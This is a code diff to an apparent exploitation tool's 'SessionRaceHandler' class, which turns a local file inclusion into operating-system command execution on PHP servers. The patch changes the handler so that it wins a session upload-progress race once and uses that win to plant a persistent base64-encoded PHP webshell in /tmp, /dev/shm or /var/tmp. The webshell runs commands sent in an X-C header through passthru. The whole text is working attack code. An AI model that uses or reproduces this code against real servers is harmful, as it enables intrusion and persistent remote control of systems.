@@ -671,9 +671,10 @@ class SessionRaceHandler(BaseRceHandler):
     """OS-shell via session upload progress race condition.
 
     When ``session.upload_progress.cleanup`` is On (default), the
-    session data is removed after the upload finishes.  Every command
-    execution requires a new race: trickle-upload to keep the session
-    file alive while racing to include it via LFI.
+    session data is removed after the upload finishes.  Instead of
+    re-racing for every command, we race ONCE during setup to write
+    a persistent webshell to disk via ``file_put_contents()``, then
+    include that webshell for all subsequent commands.
     """
 
     UPLOAD_SIZE = 200000
@@ -681,6 +682,8 @@ class SessionRaceHandler(BaseRceHandler):
     CHUNK_DELAY = 0.005
     LFI_THREADS = 15
     MAX_RACE_ATTEMPTS = 50
+
+    SHELL_DIRS = ['/tmp', '/dev/shm', '/var/tmp']
 
     def __init__(self, *args, **kwargs):
         super().__init__(*args, **kwargs)
@@ -691,34 +694,85 @@ class SessionRaceHandler(BaseRceHandler):
         self._session_id = 'bttealfi' + random_string()
         self._session_file = (
             f'{self._save_path}/sess_{self._session_id}')
+        self._shell_name = f'bttea_os_{random_string()}.php'
+        self._shell_path = None
 
     def setup(self):
-        test_marker = random_string()
-        output = self.execute(f'echo {test_marker}')
-        if output and test_marker in output:
-            return True
-        return False
-
-    def execute(self, cmd):
-        hex_cmd = cmd.encode().hex()
-        php_code = (
+        webshell_code = (
             f'<?php echo"{self.prefix_marker}";'
-            f'passthru(hex2bin("{hex_cmd}"));'
+            f'passthru($_SERVER["HTTP_X_C"]);'
             f'echo"{self.suffix_marker}";?>')
+        webshell_b64 = base64.b64encode(
+            webshell_code.encode()).decode()
 
-        for attempt in range(1, self.MAX_RACE_ATTEMPTS + 1):
-            result = self._race_once(php_code)
-            if result == 'Q':
-                return 'Q'
-            if result is not None:
-                return result
+        setup_marker = random_string()
+
+        for shell_dir in self.SHELL_DIRS:
+            shell_path = f'{shell_dir}/{self._shell_name}'
+            self.logger.debug(
+                f"writing webshell to {shell_path} via "
+                f"session race")
+
+            # PHP code that writes the webshell and echoes a marker
+            dropper = (
+                f'<?php '
+                f'file_put_contents("{shell_path}",'
+                f'base64_decode("{webshell_b64}"));'
+                f'echo "{setup_marker}";'
+                f'?>')
+
+            won = self._race_to_include(dropper, setup_marker)
+            if won == 'Q':
+                return False
+            if not won:
+                continue
+
+            # Verify the webshell works
+            self._shell_path = shell_path
+            test_marker = random_string()
+            output = self.execute(f'echo {test_marker}')
+            if output and test_marker in output:
+                self.logger.debug(
+                    f"persistent webshell verified at "
+                    f"{shell_path}")
+                return True
+            self._shell_path = None
 
         self.logger.debug(
-            f"session race failed after {self.MAX_RACE_ATTEMPTS} "
-            f"attempts for command: {cmd[:80]}")
-        return None
+            "failed to write persistent webshell via "
+            "session race")
+        return False
 
-    def _race_once(self, php_code):
+    def cleanup(self):
+        if self._shell_path:
+            self.logger.debug(
+                f"removing webshell at {self._shell_path}")
+            self.execute(f'rm -f {self._shell_path}')
+
+    def execute(self, cmd):
+        if not self._shell_path:
+            return None
+        resp = self._send_lfi(
+            self._shell_path,
+            extra_headers={'X-C': cmd})
+        if resp == 'Q':
+            return 'Q'
+        if resp is None:
+            return None
+        return self._extract_output(resp.body)
+
+    def _race_to_include(self, php_code, marker):
+        for attempt in range(1, self.MAX_RACE_ATTEMPTS + 1):
+            result = self._race_once(php_code, marker)
+            if result == 'Q':
+                return 'Q'
+            if result:
+                self.logger.debug(
+                    f"session race won on attempt {attempt}")
+                return True
+        return False
+
+    def _race_once(self, php_code, marker):
         cfg = self.config
         target = cfg.target.parsed_url
         boundary = f'BTteaLFI{random_string()}'
@@ -795,13 +849,12 @@ class SessionRaceHandler(BaseRceHandler):
         t.start()
         upload_started.wait(timeout=3)
 
-        result = self._parallel_include()
+        result = self._parallel_include(marker)
         upload_done.wait(timeout=5)
         return result
 
-    def _parallel_include(self):
+    def _parallel_include(self, marker):
         found = threading.Event()
-        result_holder = [None]
 
         def lfi_worker():
             if found.is_set():
@@ -812,9 +865,7 @@ class SessionRaceHandler(BaseRceHandler):
                 if resp == 'Q':
                     return
                 if (resp and resp != ''
-                        and self.prefix_marker in resp.body):
-                    output = self._extract_output(resp.body)
-                    result_holder[0] = output
+                        and marker in resp.body):
                     found.set()
             except Exception:
                 pass
@@ -827,9 +878,7 @@ class SessionRaceHandler(BaseRceHandler):
         for t in threads:
             t.join(timeout=self.config.timeout + 2)
 
-        if found.is_set():
-            return result_holder[0]
-        return None
+        return found.is_set()
 
 
 # ======================================================================
